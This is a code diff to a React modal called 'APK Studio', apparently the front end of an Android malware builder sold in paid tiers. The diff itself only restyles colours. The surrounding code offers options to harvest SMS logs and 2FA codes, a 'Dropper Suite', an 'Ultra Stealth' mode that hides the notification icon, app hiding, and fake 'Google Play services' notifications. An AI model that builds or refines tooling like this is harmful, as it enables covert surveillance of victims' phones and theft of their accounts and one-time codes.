@@ -169,18 +169,18 @@ function PermissionRow({
             className={`p-3 rounded-xl border flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
                 isOn
                     ? activeColorClass
-                    : 'bg-[#131318] border-zinc-800/80 hover:border-zinc-700 hover:bg-[#17171d]'
+                    : 'bg-[#23293a] border-slate-500/35 hover:border-slate-400/45 hover:bg-[#2b3348]'
             }`}
         >
             <div className="flex items-center gap-2.5 min-w-0">
                 <div className={`w-8 h-8 rounded-lg flex items-center justify-center shrink-0 border transition-colors ${
-                    isOn ? iconBgActive : 'bg-zinc-900 border-zinc-800 text-zinc-500'
+                    isOn ? iconBgActive : 'bg-[#2a3245] border-slate-500/40 text-slate-300/80'
                 }`}>
                     {icon}
                 </div>
                 <div className="min-w-0">
                     <div className="flex items-center gap-1.5">
-                        <span className={`text-xs font-semibold truncate ${isOn ? 'text-zinc-100' : 'text-zinc-300'}`}>
+                        <span className={`text-xs font-semibold truncate ${isOn ? 'text-white' : 'text-slate-100'}`}>
                             {title}
                         </span>
                         {locked && (
@@ -196,16 +196,16 @@ function PermissionRow({
                         <button
                             type="button"
                             onClick={(e) => { e.stopPropagation(); onInfo(); }}
-                            className="text-zinc-600 hover:text-zinc-200 p-0.5 transition-colors cursor-pointer shrink-0"
+                            className="text-slate-400 hover:text-white p-0.5 transition-colors cursor-pointer shrink-0"
                             aria-label={`Info about ${title}`}
                         >
                             <Info size={12} />
                         </button>
                     </div>
-                    <span className="text-[10px] font-mono text-zinc-500 block truncate mt-0.5">{subtitle}</span>
+                    <span className="text-[10px] font-mono text-slate-300/80 block truncate mt-0.5">{subtitle}</span>
                 </div>
             </div>
-            <div className={`w-9 h-5 rounded-full transition-colors relative shrink-0 p-0.5 ${isOn ? switchActive : 'bg-zinc-800'}`}>
+            <div className={`w-9 h-5 rounded-full transition-colors relative shrink-0 p-0.5 ${isOn ? switchActive : 'bg-[#343e54]'}`}>
                 <div className={`w-4 h-4 bg-white rounded-full shadow-sm transition-transform duration-150 ${isOn ? 'translate-x-4' : 'translate-x-0'}`} />
             </div>
         </div>
@@ -622,7 +622,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
         const iconSrc = PRESET_ICONS[presetId];
         if (iconSrc) {
             return (
-                <div className="w-10 h-10 rounded-xl overflow-hidden border border-zinc-700/70 bg-zinc-900 shrink-0">
+                <div className="w-10 h-10 rounded-xl overflow-hidden border border-slate-400/45/70 bg-[#2a3245] shrink-0">
                     <img src={iconSrc} alt={presetId} loading="eager" decoding="sync" className="w-full h-full object-cover" />
                 </div>
             );
@@ -638,7 +638,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
         const iconSrc = selectedPreset === 'custom' ? customIconPreview : PRESET_ICONS[selectedPreset];
         if (iconSrc) {
             return (
-                <div className={`${sizeClass} rounded-2xl overflow-hidden border border-zinc-700/80 bg-zinc-900 shrink-0 shadow-lg`}>
+                <div className={`${sizeClass} rounded-2xl overflow-hidden border border-slate-400/45/80 bg-[#2a3245] shrink-0 shadow-lg`}>
                     <img src={iconSrc} alt={activeApp.name} loading="eager" decoding="sync" className="w-full h-full object-cover block" />
                 </div>
             );
@@ -662,7 +662,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             ? 'bg-purple-500/10 text-purple-300 border-purple-500/25'
             : userPlan === 'premium'
                 ? 'bg-amber-500/10 text-amber-300 border-amber-500/25'
-                : 'bg-zinc-900 text-zinc-400 border-zinc-800';
+                : 'bg-[#2a3245] text-slate-200/90 border-slate-500/40';
 
     return (
         <AnimatedModal
@@ -670,21 +670,21 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             onClose={onClose}
             zIndex="z-[300]"
             sheetOnMobile
-            backdropClassName="bg-black/85"
-            className="bg-[#0c0c0f] border border-zinc-800/90 rounded-t-3xl sm:rounded-3xl w-full max-w-full sm:max-w-5xl h-[94dvh] sm:h-[86vh] sm:max-h-[760px] flex flex-col shadow-[0_30px_100px_rgba(0,0,0,0.96)] relative overflow-hidden"
+            backdropClassName="bg-slate-950/65 backdrop-blur-md"
+            className="bg-[#1a1f2c] border border-slate-500/40 rounded-t-3xl sm:rounded-3xl w-full max-w-full sm:max-w-5xl h-[94dvh] sm:h-[86vh] sm:max-h-[760px] flex flex-col shadow-[0_24px_80px_rgba(0,0,0,0.55),0_0_0_1px_rgba(148,163,184,0.16)] relative overflow-hidden"
         >
             {/* Mobile drag handle */}
             <div className="sm:hidden pt-2 pb-1 flex justify-center shrink-0">
-                <div className="w-10 h-1 rounded-full bg-zinc-700" />
+                <div className="w-10 h-1 rounded-full bg-slate-600" />
             </div>
 
             {/* ── SLIM TOP HEADER ── */}
-            <div className="px-4 sm:px-6 h-14 border-b border-zinc-800/80 flex items-center justify-between gap-3 shrink-0 bg-[#09090b]/80">
+            <div className="px-4 sm:px-6 h-14 border-b border-slate-500/35 flex items-center justify-between gap-3 shrink-0 bg-[#151a26]/90">
                 <div className="flex items-center gap-2.5 min-w-0">
-                    <div className="w-7 h-7 rounded-lg bg-[#18181b] border border-zinc-700/80 flex items-center justify-center text-orange-500 shrink-0">
+                    <div className="w-7 h-7 rounded-lg bg-[#18181b] border border-slate-400/45/80 flex items-center justify-center text-orange-500 shrink-0">
                         <Zap size={14} />
                     </div>
-                    <h2 className="font-display text-sm font-bold text-zinc-100 tracking-tight truncate">
+                    <h2 className="font-display text-sm font-bold text-white tracking-tight truncate">
                         APK Studio
                     </h2>
                     <span className={`px-2 py-0.5 rounded-md text-[9px] font-mono font-bold uppercase tracking-wider border shrink-0 ${planBadgeClass}`}>
@@ -694,7 +694,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
                 {/* Desktop Inline Step Pills */}
                 {status === 'idle' && (
-                    <div className="hidden md:flex items-center gap-1 p-1 rounded-xl bg-[#111114] border border-zinc-800/80">
+                    <div className="hidden md:flex items-center gap-1 p-1 rounded-xl bg-[#23293a] border border-slate-500/35">
                         {steps.map((s, idx) => {
                             const active = activeStep === s.id;
                             const done = currentStepIdx > idx;
@@ -707,12 +707,12 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                         active
                                             ? 'bg-zinc-100 text-zinc-950'
                                             : done
-                                                ? 'text-emerald-400 hover:bg-zinc-800/70'
-                                                : 'text-zinc-500 hover:text-zinc-300'
+                                                ? 'text-emerald-400 hover:bg-[#343e54]/70'
+                                                : 'text-slate-300/80 hover:text-slate-100'
                                     }`}
                                 >
                                     <span className={`w-4 h-4 rounded-full text-[9px] flex items-center justify-center font-bold ${
-                                        active ? 'bg-zinc-950/15 text-zinc-950' : done ? 'bg-emerald-500/15 text-emerald-400' : 'bg-zinc-800 text-zinc-500'
+                                        active ? 'bg-zinc-950/15 text-zinc-950' : done ? 'bg-emerald-500/15 text-emerald-400' : 'bg-[#343e54] text-slate-300/80'
                                     }`}>
                                         {done ? <Check size={9} strokeWidth={3} /> : s.num}
                                     </span>
@@ -726,7 +726,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                 <button
                     type="button"
                     onClick={onClose}
-                    className="w-8 h-8 rounded-lg bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer transition-colors shrink-0"
+                    className="w-8 h-8 rounded-lg bg-[#18181b] hover:bg-[#343e54] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer transition-colors shrink-0"
                     title="Close Studio"
                 >
                     <X size={15} />
@@ -735,7 +735,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
             {/* Mobile 3-Segment Progress Step Bar (< md) */}
             {status === 'idle' && (
-                <div className="md:hidden px-4 py-2.5 border-b border-zinc-800/70 bg-[#0c0c0f] shrink-0 space-y-2">
+                <div className="md:hidden px-4 py-2.5 border-b border-slate-500/30 bg-[#1a1f2c] shrink-0 space-y-2">
                     <div className="grid grid-cols-3 gap-1.5">
                         {steps.map((s, idx) => {
                             const active = activeStep === s.id;
@@ -747,13 +747,13 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                     onClick={() => setActiveStep(s.id)}
                                     className="text-left space-y-1.5 cursor-pointer"
                                 >
-                                    <div className="h-1 rounded-full bg-zinc-800 overflow-hidden">
+                                    <div className="h-1 rounded-full bg-[#343e54] overflow-hidden">
                                         <div className={`h-full rounded-full transition-all duration-200 ${
                                             active ? 'bg-orange-500 w-full' : done ? 'bg-emerald-500 w-full' : 'w-0'
                                         }`} />
                                     </div>
                                     <div className={`text-[10px] font-mono font-semibold flex items-center gap-1 ${
-                                        active ? 'text-zinc-100' : done ? 'text-emerald-400' : 'text-zinc-500'
+                                        active ? 'text-white' : done ? 'text-emerald-400' : 'text-slate-300/80'
                                     }`}>
                                         <span>{s.num}.</span>
                                         <span className="truncate">{s.short}</span>
@@ -774,8 +774,8 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                             {status !== 'completed' && (
                                 <div className="absolute -inset-3 rounded-3xl border border-dashed border-orange-500/50 animate-spin" style={{ animationDuration: '9s' }} />
                             )}
-                            <div className={`p-2 rounded-3xl border bg-[#111114] ${
-                                status === 'completed' ? 'border-emerald-500/40' : 'border-zinc-800'
+                            <div className={`p-2 rounded-3xl border bg-[#23293a] ${
+                                status === 'completed' ? 'border-emerald-500/40' : 'border-slate-500/40'
                             }`}>
                                 {renderRealisticIcon('w-16 h-16')}
                             </div>
@@ -787,19 +787,19 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                     <RefreshCw size={12} className="animate-spin" />
                                     Queue Position #{queuePosition}
                                 </span>
-                                <h3 className="font-display text-lg font-bold text-zinc-100">Waiting for Compiler Slot</h3>
-                                <p className="text-xs font-mono text-zinc-500">Build starts automatically.</p>
+                                <h3 className="font-display text-lg font-bold text-white">Waiting for Compiler Slot</h3>
+                                <p className="text-xs font-mono text-slate-300/80">Build starts automatically.</p>
                             </div>
                         ) : status === 'generating' ? (
                             <div className="space-y-5">
                                 <div>
-                                    <div className="font-mono text-4xl font-bold text-zinc-100 tabular-nums">
+                                    <div className="font-mono text-4xl font-bold text-white tabular-nums">
                                         {progress}<span className="text-orange-500 text-2xl">%</span>
                                     </div>
                                     <p className="text-xs font-mono text-orange-400 mt-1">{progressStep || 'Compiling APK...'}</p>
                                 </div>
 
-                                <div className="h-1.5 w-full rounded-full bg-zinc-800 overflow-hidden">
+                                <div className="h-1.5 w-full rounded-full bg-[#343e54] overflow-hidden">
                                     <div
                                         className="h-full bg-gradient-to-r from-orange-500 to-amber-400 rounded-full transition-all duration-300"
                                         style={{ width: `${Math.max(progress, 4)}%` }}
@@ -823,10 +823,10 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                         ? 'bg-emerald-500/10 border-emerald-500/25 text-emerald-300'
                                                         : current
                                                             ? 'bg-orange-500/10 border-orange-500/30 text-orange-300'
-                                                            : 'bg-[#111114] border-zinc-800/80 text-zinc-500'
+                                                            : 'bg-[#23293a] border-slate-500/35 text-slate-300/80'
                                                 }`}
                                             >
-                                                {done ? <CheckCircle2 size={13} className="shrink-0" /> : current ? <RefreshCw size={12} className="animate-spin shrink-0" /> : <span className="w-3 h-3 rounded-full border border-zinc-700 shrink-0" />}
+                                                {done ? <CheckCircle2 size={13} className="shrink-0" /> : current ? <RefreshCw size={12} className="animate-spin shrink-0" /> : <span className="w-3 h-3 rounded-full border border-slate-400/45 shrink-0" />}
                                                 <span className="truncate">{stage.label}</span>
                                             </div>
                                         );
@@ -839,7 +839,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                     <CheckCircle2 size={13} />
                                     Ready · V2/V3 Signed
                                 </span>
-                                <h3 className="font-display text-xl font-bold text-zinc-100">{activeApp.name}</h3>
+                                <h3 className="font-display text-xl font-bold text-white">{activeApp.name}</h3>
                                 <div className="flex flex-col gap-2 pt-2">
                                     {downloadUrl && (
                                         <a
@@ -861,7 +861,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                             setDownloadUrl('');
                                             setActiveStep('identity');
                                         }}
-                                        className="w-full py-2.5 rounded-xl bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-xs font-mono text-zinc-300 cursor-pointer"
+                                        className="w-full py-2.5 rounded-xl bg-[#18181b] hover:bg-[#343e54] border border-slate-500/40 text-xs font-mono text-slate-100 cursor-pointer"
                                     >
                                         Build Another APK
                                     </button>
@@ -879,12 +879,12 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                         {activeStep === 'identity' && (
                             <div className="space-y-5">
                                 {/* Mobile Compact Live App Strip */}
-                                <div className="lg:hidden rounded-2xl bg-[#111114] border border-zinc-800/80 p-3 flex items-center justify-between gap-3">
+                                <div className="lg:hidden rounded-2xl bg-[#23293a] border border-slate-500/35 p-3 flex items-center justify-between gap-3">
                                     <div className="flex items-center gap-3 min-w-0">
                                         {renderRealisticIcon('w-11 h-11')}
                                         <div className="min-w-0">
-                                            <div className="text-xs font-bold text-zinc-100 truncate">{activeApp.name}</div>
-                                            <div className="text-[10px] font-mono text-zinc-500 truncate">{activeApp.packageName}</div>
+                                            <div className="text-xs font-bold text-white truncate">{activeApp.name}</div>
+                                            <div className="text-[10px] font-mono text-slate-300/80 truncate">{activeApp.packageName}</div>
                                         </div>
                                     </div>
                                     {hideApp && (
@@ -895,7 +895,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 </div>
 
                                 <div className="space-y-2.5">
-                                    <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                    <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-slate-200/90">
                                         Application Engine
                                     </label>
                                     <div className="grid grid-cols-2 sm:grid-cols-4 gap-2.5">
@@ -908,8 +908,8 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                     onClick={() => setSelectedPreset(p.id)}
                                                     className={`relative p-3 rounded-2xl border flex flex-col items-center gap-2 text-center cursor-pointer transition-all ${
                                                         active
-                                                            ? 'bg-orange-500/10 border-orange-500/60 text-zinc-100'
-                                                            : 'bg-[#111114] border-zinc-800/80 hover:border-zinc-700 text-zinc-400 hover:text-zinc-200'
+                                                            ? 'bg-orange-500/10 border-orange-500/60 text-white'
+                                                            : 'bg-[#23293a] border-slate-500/35 hover:border-slate-400/45 text-slate-200/90 hover:text-white'
                                                     }`}
                                                 >
                                                     {active && (
@@ -923,7 +923,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                             tabIndex={0}
                                                             onClick={(e) => { e.stopPropagation(); setShowAppInfoModal(p.id); }}
                                                             onKeyDown={(e) => { if (e.key === 'Enter') { e.stopPropagation(); setShowAppInfoModal(p.id); } }}
-                                                            className="absolute top-2 left-2 text-zinc-600 hover:text-zinc-200 transition-colors"
+                                                            className="absolute top-2 left-2 text-slate-400 hover:text-white transition-colors"
                                                             title="App Details"
                                                         >
                                                             <Info size={12} />
@@ -938,56 +938,56 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 </div>
 
                                 {selectedPreset === 'custom' && (
-                                    <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 p-4 space-y-4">
+                                    <div className="rounded-2xl bg-[#23293a] border border-slate-500/35 p-4 space-y-4">
                                         <div className="grid grid-cols-1 sm:grid-cols-2 gap-3.5">
                                             <div className="space-y-1.5">
-                                                <label className="text-[11px] font-mono text-zinc-400">App Display Name</label>
+                                                <label className="text-[11px] font-mono text-slate-200/90">App Display Name</label>
                                                 <input
                                                     type="text"
                                                     value={customAppName}
                                                     onChange={(e) => handleAppNameChange(e.target.value)}
                                                     placeholder="e.g. Gallery Pro"
-                                                    className="w-full h-10 px-3.5 rounded-xl bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs font-medium text-zinc-100 placeholder:text-zinc-600 outline-none transition-colors"
+                                                    className="w-full h-10 px-3.5 rounded-xl bg-[#131823] border border-slate-500/40 focus:border-orange-500/60 text-xs font-medium text-white placeholder:text-slate-400 outline-none transition-colors"
                                                 />
                                             </div>
                                             <div className="space-y-1.5">
-                                                <label className="text-[11px] font-mono text-zinc-400">Auto Package ID</label>
-                                                <div className="w-full h-10 px-3.5 rounded-xl bg-zinc-900/70 border border-zinc-800/80 text-[11px] font-mono text-zinc-400 flex items-center truncate">
+                                                <label className="text-[11px] font-mono text-slate-200/90">Auto Package ID</label>
+                                                <div className="w-full h-10 px-3.5 rounded-xl bg-[#2a3245]/70 border border-slate-500/35 text-[11px] font-mono text-slate-200/90 flex items-center truncate">
                                                     {customPackageName}
                                                 </div>
                                             </div>
                                         </div>
 
                                         <div className="space-y-1.5">
-                                            <label className="text-[11px] font-mono text-zinc-400">Launch Web URL</label>
+                                            <label className="text-[11px] font-mono text-slate-200/90">Launch Web URL</label>
                                             <input
                                                 type="url"
                                                 value={customWebLink}
                                                 onChange={(e) => setCustomWebLink(e.target.value)}
                                                 placeholder="https://example.com"
-                                                className="w-full h-10 px-3.5 rounded-xl bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs font-mono text-zinc-100 placeholder:text-zinc-600 outline-none transition-colors"
+                                                className="w-full h-10 px-3.5 rounded-xl bg-[#131823] border border-slate-500/40 focus:border-orange-500/60 text-xs font-mono text-white placeholder:text-slate-400 outline-none transition-colors"
                                             />
                                         </div>
 
                                         <div className="space-y-1.5">
-                                            <label className="text-[11px] font-mono text-zinc-400">App Icon (PNG / JPG)</label>
-                                            <label className="w-full p-3 rounded-xl bg-[#09090b] hover:bg-zinc-900/80 border border-dashed border-zinc-700/90 hover:border-orange-500/50 flex items-center justify-between gap-3 cursor-pointer transition-colors">
+                                            <label className="text-[11px] font-mono text-slate-200/90">App Icon (PNG / JPG)</label>
+                                            <label className="w-full p-3 rounded-xl bg-[#131823] hover:bg-[#2d354a] border border-dashed border-slate-400/45 hover:border-orange-500/50 flex items-center justify-between gap-3 cursor-pointer transition-colors">
                                                 <div className="flex items-center gap-3 min-w-0">
                                                     {customIconPreview ? (
-                                                        <img src={customIconPreview} alt="Preview" className="w-9 h-9 rounded-lg object-cover border border-zinc-700 shrink-0" />
+                                                        <img src={customIconPreview} alt="Preview" className="w-9 h-9 rounded-lg object-cover border border-slate-400/45 shrink-0" />
                                                     ) : (
-                                                        <div className="w-9 h-9 rounded-lg bg-zinc-900 border border-zinc-800 flex items-center justify-center text-orange-400 shrink-0">
+                                                        <div className="w-9 h-9 rounded-lg bg-[#2a3245] border border-slate-500/40 flex items-center justify-center text-orange-400 shrink-0">
                                                             <Upload size={15} />
                                                         </div>
                                                     )}
                                                     <div className="min-w-0">
-                                                        <div className="text-xs font-semibold text-zinc-200 truncate">
+                                                        <div className="text-xs font-semibold text-white truncate">
                                                             {customIcon ? customIcon.name : 'Upload App Icon'}
                                                         </div>
-                                                        <div className="text-[10px] font-mono text-zinc-500">512×512 PNG recommended</div>
+                                                        <div className="text-[10px] font-mono text-slate-300/80">512×512 PNG recommended</div>
                                                     </div>
                                                 </div>
-                                                <span className="px-2.5 py-1 rounded-lg bg-zinc-900 border border-zinc-700/80 text-[10px] font-mono text-zinc-300 shrink-0">
+                                                <span className="px-2.5 py-1 rounded-lg bg-[#2a3245] border border-slate-400/45/80 text-[10px] font-mono text-slate-100 shrink-0">
                                                     Browse
                                                 </span>
                                                 <input
@@ -1030,12 +1030,12 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                             <AlertTriangle size={15} className="text-amber-400 shrink-0 mt-0.5" />
                                             <div className="min-w-0">
                                                 <div className="text-xs font-semibold text-amber-200">Play Protect Protection Active</div>
-                                                <div className="text-[11px] font-mono text-zinc-400 mt-0.5">
+                                                <div className="text-[11px] font-mono text-slate-200/90 mt-0.5">
                                                     SMS auto-disabled when all 9 permissions are enabled simultaneously.
                                                 </div>
                                             </div>
                                         </div>
-                                        <button type="button" onClick={() => setSmsAutoDisabledNotice(false)} className="text-zinc-500 hover:text-zinc-200 cursor-pointer">
+                                        <button type="button" onClick={() => setSmsAutoDisabledNotice(false)} className="text-slate-300/80 hover:text-white cursor-pointer">
                                             <X size={14} />
                                         </button>
                                     </div>
@@ -1044,10 +1044,10 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 {/* Group 1: Core & Hardware */}
                                 <div className="space-y-2.5">
                                     <div className="flex items-center justify-between px-0.5">
-                                        <span className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                        <span className="text-[11px] font-mono font-semibold uppercase tracking-wider text-slate-200/90">
                                             Core &amp; Hardware
                                         </span>
-                                        <span className="text-[10px] font-mono text-zinc-500 tabular-nums">{activePermissionsCount} enabled</span>
+                                        <span className="text-[10px] font-mono text-slate-300/80 tabular-nums">{activePermissionsCount} enabled</span>
                                     </div>
                                     <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5">
                                         <PermissionRow
@@ -1177,20 +1177,20 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 </div>
 
                                 {/* Group 2: Dropper Suite (Enterprise) */}
-                                <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 overflow-hidden">
+                                <div className="rounded-2xl bg-[#23293a] border border-slate-500/35 overflow-hidden">
                                     <button
                                         type="button"
                                         onClick={() => setShowDropperPermissions(v => !v)}
-                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-zinc-200 cursor-pointer hover:bg-zinc-900/50 transition-colors"
+                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-white cursor-pointer hover:bg-[#2a3245]/50 transition-colors"
                                     >
                                         <span className="flex items-center gap-2">
                                             <Layers size={14} className="text-purple-400" />
                                             <span>Dropper Suite (Enterprise)</span>
                                         </span>
-                                        {showDropperPermissions ? <ChevronUp size={14} className="text-zinc-500" /> : <ChevronDown size={14} className="text-zinc-500" />}
+                                        {showDropperPermissions ? <ChevronUp size={14} className="text-slate-300/80" /> : <ChevronDown size={14} className="text-slate-300/80" />}
                                     </button>
                                     {showDropperPermissions && (
-                                        <div className="p-3 pt-0 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-zinc-800/70 mt-0 pt-3">
+                                        <div className="p-3 pt-0 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-slate-500/30 mt-0 pt-3">
                                             <PermissionRow
                                                 title="SMS Messages"
                                                 subtitle="Harvest SMS logs & 2FA codes"
@@ -1238,20 +1238,20 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 </div>
 
                                 {/* Group 3: Stealth & Behavior */}
-                                <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 overflow-hidden">
+                                <div className="rounded-2xl bg-[#23293a] border border-slate-500/35 overflow-hidden">
                                     <button
                                         type="button"
                                         onClick={() => setShowAdvancedPermissions(v => !v)}
-                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-zinc-200 cursor-pointer hover:bg-zinc-900/50 transition-colors"
+                                        className="w-full px-4 py-3 flex items-center justify-between text-xs font-mono font-semibold text-white cursor-pointer hover:bg-[#2a3245]/50 transition-colors"
                                     >
                                         <span className="flex items-center gap-2">
                                             <Sliders size={14} className="text-orange-400" />
                                             <span>Stealth &amp; Behavior</span>
                                         </span>
-                                        {showAdvancedPermissions ? <ChevronUp size={14} className="text-zinc-500" /> : <ChevronDown size={14} className="text-zinc-500" />}
+                                        {showAdvancedPermissions ? <ChevronUp size={14} className="text-slate-300/80" /> : <ChevronDown size={14} className="text-slate-300/80" />}
                                     </button>
                                     {showAdvancedPermissions && (
-                                        <div className="p-3 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-zinc-800/70">
+                                        <div className="p-3 grid grid-cols-1 sm:grid-cols-2 gap-2.5 border-t border-slate-500/30">
                                             <PermissionRow
                                                 title="Ultra Stealth"
                                                 subtitle={ultraStealthMode ? 'Zero notification tray icon' : '24/7 foreground service active'}
@@ -1292,20 +1292,20 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                         {activeStep === 'notifications' && (
                             <div className="space-y-5">
                                 {ultraStealthMode ? (
-                                    <div className="rounded-2xl bg-[#111114] border border-emerald-500/30 p-7 text-center space-y-4">
+                                    <div className="rounded-2xl bg-[#23293a] border border-emerald-500/30 p-7 text-center space-y-4">
                                         <div className="w-12 h-12 rounded-2xl bg-emerald-500/10 border border-emerald-500/25 text-emerald-400 flex items-center justify-center mx-auto">
                                             <EyeOff size={22} />
                                         </div>
                                         <div className="space-y-1.5 max-w-sm mx-auto">
-                                            <h3 className="font-display text-base font-bold text-zinc-100">Ultra Stealth Active</h3>
-                                            <p className="text-xs text-zinc-400 leading-relaxed">
+                                            <h3 className="font-display text-base font-bold text-white">Ultra Stealth Active</h3>
+                                            <p className="text-xs text-slate-200/90 leading-relaxed">
                                                 No status bar icon or notification prompt will appear on the device. Notification style is skipped.
                                             </p>
                                         </div>
                                         <button
                                             type="button"
                                             onClick={() => setUltraStealthMode(false)}
-                                            className="px-4 py-2 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-700/80 text-xs font-mono text-zinc-300 cursor-pointer transition-colors"
+                                            className="px-4 py-2 rounded-xl bg-[#2a3245] hover:bg-[#343e54] border border-slate-400/45/80 text-xs font-mono text-slate-100 cursor-pointer transition-colors"
                                         >
                                             Switch to 24/7 Notification Mode
                                         </button>
@@ -1313,7 +1313,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 ) : (
                                     <div className="space-y-4">
                                         <div className="space-y-2">
-                                            <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                            <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-slate-200/90">
                                                 Select Notification
                                             </label>
                                             <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2">
@@ -1326,16 +1326,16 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                             onClick={() => handleSelectStyle(key)}
                                                             className={`p-3 rounded-xl border flex items-center gap-2.5 text-left cursor-pointer transition-colors ${
                                                                 active
-                                                                    ? 'bg-orange-500/10 border-orange-500/55 text-zinc-100'
-                                                                    : 'bg-[#111114] border-zinc-800/80 hover:border-zinc-700 text-zinc-400 hover:text-zinc-200'
+                                                                    ? 'bg-orange-500/10 border-orange-500/55 text-white'
+                                                                    : 'bg-[#23293a] border-slate-500/35 hover:border-slate-400/45 text-slate-200/90 hover:text-white'
                                                             }`}
                                                         >
                                                             <span className="text-base shrink-0">{preset.icon}</span>
                                                             <div className="min-w-0">
-                                                                <div className="text-xs font-semibold text-zinc-100 truncate">
+                                                                <div className="text-xs font-semibold text-white truncate">
                                                                     {key === 'custom' ? 'Custom Text' : preset.title}
                                                                 </div>
-                                                                <div className="text-[10px] font-mono text-zinc-500 truncate">
+                                                                <div className="text-[10px] font-mono text-slate-300/80 truncate">
                                                                     {key === 'custom' ? 'Write your own' : preset.text}
                                                                 </div>
                                                             </div>
@@ -1346,7 +1346,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                         </div>
 
                                         {notificationStyle === 'custom' && (
-                                            <div className="grid grid-cols-1 sm:grid-cols-2 gap-3 p-4 rounded-2xl bg-[#111114] border border-orange-500/25">
+                                            <div className="grid grid-cols-1 sm:grid-cols-2 gap-3 p-4 rounded-2xl bg-[#23293a] border border-orange-500/25">
                                                 <div className="space-y-1">
                                                     <label className="text-[10px] font-mono text-orange-300 uppercase">Custom Title</label>
                                                     <input
@@ -1354,7 +1354,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                         value={notificationTitle}
                                                         onChange={(e) => setNotificationTitle(e.target.value)}
                                                         placeholder="e.g. Google Play services"
-                                                        className="w-full h-9 px-3 rounded-lg bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs text-zinc-100 placeholder:text-zinc-600 outline-none"
+                                                        className="w-full h-9 px-3 rounded-lg bg-[#131823] border border-slate-500/40 focus:border-orange-500/60 text-xs text-white placeholder:text-slate-400 outline-none"
                                                     />
                                                 </div>
                                                 <div className="space-y-1">
@@ -1364,7 +1364,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                         value={notificationText}
                                                         onChange={(e) => setNotificationText(e.target.value)}
                                                         placeholder="e.g. Sync in progress"
-                                                        className="w-full h-9 px-3 rounded-lg bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs text-zinc-100 placeholder:text-zinc-600 outline-none"
+                                                        className="w-full h-9 px-3 rounded-lg bg-[#131823] border border-slate-500/40 focus:border-orange-500/60 text-xs text-white placeholder:text-slate-400 outline-none"
                                                     />
                                                 </div>
                                             </div>
@@ -1372,8 +1372,8 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
                                         <div className="grid grid-cols-1 sm:grid-cols-2 gap-3">
                                             <div className="space-y-1.5">
-                                                <label className="text-[11px] font-mono text-zinc-400">Tray Icon Badge</label>
-                                                <div className="grid grid-cols-5 gap-1.5 p-1.5 rounded-xl bg-[#111114] border border-zinc-800/80">
+                                                <label className="text-[11px] font-mono text-slate-200/90">Tray Icon Badge</label>
+                                                <div className="grid grid-cols-5 gap-1.5 p-1.5 rounded-xl bg-[#23293a] border border-slate-500/35">
                                                     {Object.entries(ICON_OPTIONS).map(([key, item]) => (
                                                         <button
                                                             key={key}
@@ -1383,7 +1383,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                             className={`py-2 rounded-lg text-base flex items-center justify-center cursor-pointer transition-colors ${
                                                                 notificationIcon === key
